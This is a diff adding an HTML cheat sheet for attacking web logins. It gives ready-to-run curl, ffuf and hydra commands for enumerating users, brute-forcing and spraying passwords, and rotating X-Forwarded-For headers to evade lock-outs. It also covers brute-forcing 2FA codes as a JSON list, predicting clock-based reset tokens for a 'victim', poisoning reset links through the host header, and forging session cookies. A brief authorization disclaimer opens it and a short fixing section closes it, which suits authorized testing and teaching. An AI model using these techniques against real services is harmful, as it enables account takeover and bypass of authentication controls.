@@ -1,0 +1,282 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Authentication and sessions — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">Auth<span>entication</span></div>
+  <span class="tag">Authentication reference · by what the login gives away</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>Authentication and sessions — Reference</h1>
+    <div class="sub">Every login is a question. Listen to how it says no</div>
+  </div>
+  <div id="content">
+<p>A practical reference for attacking <strong>logins, second factors, password resets and session cookies</strong>. It is organised by what you see on the way in. Use only on systems you are authorized to test, and mind account lock-outs: on a real engagement, agree the limits first.</p>
+<h1 id="workflow">Workflow</h1>
+<pre><code><span class="ln">1. What is it? A product with a name has default credentials and known bugs.</span><span class="ln">2. Is there a way in that needs no password? Registration, forgotten password, a second door.</span><span class="ln">3. Which users exist? Messages, status codes, sizes, timing.</span><span class="ln">4. A password: defaults, the user's name, the season and the year, a short list. Then a long one.</span><span class="ln">5. Slowed down or locked out? Find out what is being counted.</span><span class="ln">6. A second step? Skip it before guessing it.</span><span class="ln">7. Forgotten password: read your own reset from end to end before touching anyone else's.</span><span class="ln">8. Inside: what is the session made of, and does it die when it should?</span></code></pre>
+<pre><code><span class="ln">B='http://TARGET'</span><span class="ln">try() { curl -s -o /dev/null -w '%{http_code} %{size_download} %{time_total}\n' "$B/login" -d "username=$1&amp;password=$2"; }</span><span class="ln">try admin wrong; try zzznobody wrong</span></code></pre>
+<h1 id="cheap-things-first">Cheap things first</h1>
+<pre><code><span class="ln">admin:admin   admin:password   admin:changeme   root:root   root:toor   guest:guest   test:test</span><span class="ln">the vendor's manual, the quick start guide, the installer's notes, the product's GitHub README</span></code></pre>
+<p>Look the product up before guessing: "PRODUCT default password", the documentation, a default-credentials list (SecLists <code>Passwords/Default-Credentials</code>, <code>cirt.net/passwords</code>). Appliances are installed once and rarely revisited.</p>
+<h1 id="which-users-exist">Which users exist</h1>
+<p>One request with a user that cannot exist, one with a user that probably does, and compare everything.</p>
+<table>
+<thead><tr><th>What differs</th><th>Example</th></tr></thead>
+<tbody>
+<tr><td>The message</td><td>"No such user" against "Wrong password"</td></tr>
+<tr><td>The status code or the redirect</td><td>200 against 302, <code>/login?e=1</code> against <code>/login?e=2</code></td></tr>
+<tr><td>The size</td><td>one byte is enough</td></tr>
+<tr><td>The time</td><td>a real user's password is checked against a slow hash: tens of milliseconds more</td></tr>
+<tr><td>Another form</td><td>registration ("that username is taken"), forgotten password ("no account with that email")</td></tr>
+<tr><td>A lock-out</td><td>only real accounts get locked</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln">for u in $(cat names.txt); do</span><span class="ln">  printf '%-14s %s\n' "$u" "$(curl -s -o /dev/null -w '%{http_code} %{size_download} %{time_total}' "$B/login" -d "username=$u&amp;password=x")"</span><span class="ln">done | sort -k4 -n</span></code></pre>
+<p>For timing, repeat each name three or more times and compare medians, and send a long password (a hundred characters) to make the hash work harder. Candidate names: the team page, email addresses (<code>first.last</code>, <code>flast</code>, <code>first</code>), commit authors, document metadata.</p>
+<pre><code><span class="ln">ffuf -u "$B/login" -d 'username=FUZZ&amp;password=x' -w names.txt -H 'Content-Type: application/x-www-form-urlencoded' -mr 'not the password'</span><span class="ln">hydra -L names.txt -p x TARGET http-post-form '/login:username=^USER^&amp;password=^PASS^:F=no rota account'</span></code></pre>
+<h1 id="the-password">The password</h1>
+<pre><code><span class="ln">for p in $(cat passwords.txt); do</span><span class="ln">  curl -s -o /dev/null -w "%{http_code} $p\n" "$B/login" -d "username=gideon&amp;password=$p"</span><span class="ln">done | grep -v '^401'</span></code></pre>
+<pre><code><span class="ln">ffuf -u "$B/login" -d 'username=gideon&amp;password=FUZZ' -w passwords.txt -H 'Content-Type: application/x-www-form-urlencoded' -fc 401</span><span class="ln">hydra -l gideon -P passwords.txt -s 8220 127.0.0.1 http-post-form '/door/rota/login:username=^USER^&amp;password=^PASS^:F=not the password'</span></code></pre>
+<p>Order of lists: the user's own name and the company's, <code>Season+Year</code> (<code>Winter2026</code>, <code>Summer2026!</code>), the top hundred, then rockyou. With many users and a lock-out, <strong>spray</strong>: one password against every user, then wait.</p>
+<h1 id="being-slowed-down">Being slowed down</h1>
+<p>Find out what is counted before trying to get round it. Lock yourself out and change one thing at a time.</p>
+<table>
+<thead><tr><th>It counts by</th><th>Get round it with</th></tr></thead>
+<tbody>
+<tr><td>Address, read from a header</td><td><code>X-Forwarded-For</code>, <code>X-Real-IP</code>, <code>Client-IP</code>, <code>True-Client-IP</code>: a new value per attempt</td></tr>
+<tr><td>Session cookie</td><td>Drop the cookies between attempts</td></tr>
+<tr><td>Username, compared exactly</td><td><code>Admin</code>, <code>admin </code> (with a space), <code>admin%00</code></td></tr>
+<tr><td>The path</td><td><code>/login/</code>, <code>/LOGIN</code>, <code>/login?x=1</code>, an older API (<code>/api/v1/login</code>)</td></tr>
+<tr><td>Wrong attempts in a row</td><td>A correct login of your own account every two attempts resets the counter</td></tr>
+<tr><td>One password per request</td><td>A list in JSON: <code>{"password": ["a", "b", "c"]}</code></td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln">n=0; for p in $(cat passwords.txt); do n=$((n+1))</span><span class="ln">  curl -s -o /dev/null -w "%{http_code} $p\n" -H "X-Forwarded-For: 10.0.$((n/250)).$((n%250))" "$B/login" -d "username=sommelier&amp;password=$p"</span><span class="ln">done | grep -v '^401'</span></code></pre>
+<p>If the error message shows the address it counted, you can see at once whether your header was believed.</p>
+<h1 id="the-second-step">The second step</h1>
+<p>Skip it before you guess it.</p>
+<pre><code><span class="ln">1. Sign in with the password. You now hold a cookie.</span><span class="ln">2. Ask for the pages behind the login with that cookie, without doing the second step.</span></code></pre>
+<table>
+<thead><tr><th>Works</th><th>Why</th></tr></thead>
+<tbody>
+<tr><td>Asking for <code>/dashboard</code> directly</td><td>The session was complete after the password</td></tr>
+<tr><td>No code, an empty code, <code>null</code></td><td>The code is only checked when it is there</td></tr>
+<tr><td><code>true</code> in JSON</td><td>A loose comparison</td></tr>
+<tr><td>A list of codes</td><td>The server looks for the right one in the list: send them all</td></tr>
+<tr><td>Every code from 0000 to 9999</td><td>Nothing counts the attempts</td></tr>
+<tr><td>Somebody else's username in the second step</td><td>The code is checked against your account, the login completed for theirs</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln">python3 -c "import json;print(json.dumps({'code':['%04d'%n for n in range(10000)]}))" &gt; codes.json</span><span class="ln">curl -s -b 'session=COOKIE' -H 'Content-Type: application/json' -d @codes.json "$B/2fa" -i | head -5</span><span class="ln blank">&nbsp;</span><span class="ln">seq -w 0 9999 | ffuf -u "$B/2fa" -b 'session=COOKIE' -d 'code=FUZZ' -w - -H 'Content-Type: application/x-www-form-urlencoded' -fc 401</span></code></pre>
+<p>A form with a field called <code>code[]</code> is telling you that the server takes a list.</p>
+<h1 id="forgotten-passwords">Forgotten passwords</h1>
+<p>Do your own reset first and read all of it: the answer, the email, the link, the token, every field of every step.</p>
+<table>
+<thead><tr><th>The token</th><th>Do</th></tr></thead>
+<tbody>
+<tr><td>Comes back in the answer</td><td>Ask for the victim's and read it</td></tr>
+<tr><td>4 to 6 digits</td><td>Try them all</td></tr>
+<tr><td>32, 40 or 64 hex characters</td><td>A hash of what? Your name, your email, the time, a counter</td></tr>
+<tr><td>Decodes from base64 or hex</td><td>Change what is inside</td></tr>
+<tr><td>Changes every second and nothing else</td><td>It is made from the clock: compute it for the second you asked</td></tr>
+<tr><td>Long, random, different every time</td><td>Leave it and attack what is around it</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln">date +%s; curl -si "$B/forgot" -d 'username=victim' | grep -i '^date'</span><span class="ln">for t in $(seq $((S-3)) $((S+3))); do</span><span class="ln">  k=$(printf %s "victim$t" | md5sum | cut -d' ' -f1)</span><span class="ln">  printf '%s %s\n' "$(curl -s -o /dev/null -w '%{http_code}' "$B/reset?token=$k")" "$k"</span><span class="ln">done</span></code></pre>
+<p>Around a good token:</p>
+<table>
+<thead><tr><th>Weakness</th><th>How</th></tr></thead>
+<tbody>
+<tr><td>The link is built from the request</td><td><code>X-Forwarded-Host: ATTACKER</code>, or a second <code>Host</code> header. The victim's email then points at you, token included. A mail scanner or the victim opens it.</td></tr>
+<tr><td>The last step says whose password it is</td><td>Go through the steps as yourself, change the <code>username</code> (or <code>email</code>, or <code>id</code>) field on the last one</td></tr>
+<tr><td>The token is not tied to the account</td><td>Use your token with their username</td></tr>
+<tr><td>The token never dies</td><td>An old email, a referer, a log</td></tr>
+<tr><td>The email field takes two addresses</td><td><code>email=victim@x&amp;email=me@y</code>, <code>email=victim@x,me@y</code>, a JSON list</td></tr>
+<tr><td>A security question</td><td>Public answers: the team page, social networks. Or register your own and see whether the answer check is tied to the account at all</td></tr>
+</tbody>
+</table>
+<h1 id="the-cookie">The cookie</h1>
+<pre><code><span class="ln">1. Sign in twice and compare. Does anything stay the same?</span><span class="ln">2. Decode every part: base64, hex, URL-encoding. Split on . : | -</span><span class="ln">3. 32 hex characters is an MD5: of your username? your id? your username and something public?</span></code></pre>
+<pre><code><span class="ln">printf %s 'YOURNAME' | md5sum;  printf %s 'YOURNAME:2026-12-28' | md5sum;  printf %s 'YOURPASSWORD' | md5sum</span></code></pre>
+<table>
+<thead><tr><th>The cookie is</th><th>Forge</th></tr></thead>
+<tbody>
+<tr><td><code>base64(user)</code> or <code>user=admin</code></td><td>Write the other name</td></tr>
+<tr><td><code>base64(user:md5(password))</code></td><td>Crack the MD5, or brute-force the cookie instead of the login</td></tr>
+<tr><td><code>user.md5(user + something public)</code></td><td>Compute it for the victim</td></tr>
+<tr><td>Signed with a secret (<code>eyJ...</code>, <code>s:...</code>)</td><td>See the JWT reference, or look for the secret</td></tr>
+</tbody>
+</table>
+<p>Sessions: is the cookie the same before and after signing in (fixation)? Does it still work after signing out, after a password change, after a week?</p>
+<h1 id="reporting-and-fixing">Reporting and fixing</h1>
+<ul>
+<li>One message, one status and one delay for every failed login, and the hash always computed.</li>
+<li>Count failures per account <strong>and</strong> per address, and take the address from the connection.</li>
+<li>The session becomes valid only when every step has passed, and the server remembers which</li>
+</ul>
+<p>account the steps were for. Nothing the client sends says whose password is being changed.</p>
+<ul>
+<li>Reset tokens: random, single use, short lived, bound to the account, and the link built from</li>
+</ul>
+<p>a configured address, never from the request.</p>
+<ul>
+<li>Remember-me cookies: a random value stored on the server, nothing computed from the user.</li>
+</ul>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='websec-reference-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
